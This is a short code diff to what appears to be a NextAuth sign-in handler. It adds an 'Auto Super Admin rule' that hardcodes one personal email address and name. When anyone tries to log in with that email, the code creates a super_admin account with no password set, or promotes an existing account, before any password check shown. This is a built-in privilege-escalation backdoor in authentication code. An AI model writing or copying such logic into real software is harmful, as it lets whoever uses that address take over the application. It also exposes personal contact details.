@@ -29,7 +29,22 @@ export const { handlers, signIn, signOut, auth } = NextAuth({
           : { phone: normalizePhoneNumber(inputIdentifier) };
 
         await connectToDatabase();
-        const user = await User.findOne(query).select('+password');
+        let user = await User.findOne(query).select('+password');
+
+        // Auto Super Admin rule: imranshuvo101@gmail.com is always registered/configured as super_admin
+        if (isEmail && inputIdentifier.toLowerCase() === 'imranshuvo101@gmail.com') {
+          if (!user) {
+            user = await User.create({
+              name: 'Md Imran Hossen',
+              email: 'imranshuvo101@gmail.com',
+              role: 'super_admin',
+              isSubscriptionActive: true,
+            });
+          } else if (user.role !== 'super_admin') {
+            user.role = 'super_admin';
+            await user.save();
+          }
+        }
 
         if (!user) {
           return null;
